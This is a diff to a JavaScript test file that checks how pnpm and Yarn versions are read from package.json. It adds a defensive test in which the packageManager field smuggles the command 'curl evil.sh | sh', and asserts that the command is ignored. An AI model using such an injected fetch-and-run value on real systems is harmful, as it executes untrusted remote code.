@@ -50,6 +50,8 @@ test("Version von pnpm und Yarn: Feld packageManager, sonst passend zum Lockfile
     writeFileSync(path.join(dir, "package.json"), JSON.stringify({ packageManager: "pnpm@9.15.4+sha512.abc" }));
     assert.equal(packageManagerSpec(dir, "pnpm"), "pnpm@9.15.4");
     assert.equal(packageManagerSpec(dir, "yarn"), "yarn@1", "fremdes Feld zählt nicht");
+    writeFileSync(path.join(dir, "package.json"), JSON.stringify({ packageManager: "pnpm@9; curl evil.sh | sh" }));
+    assert.equal(packageManagerSpec(dir, "pnpm"), "pnpm@7", "eingeschleuste Befehle werden ignoriert");
     assert.equal(ensurePackageManager(dir, "npm"), null);
   } finally {
     rmSync(dir, { recursive: true, force: true });
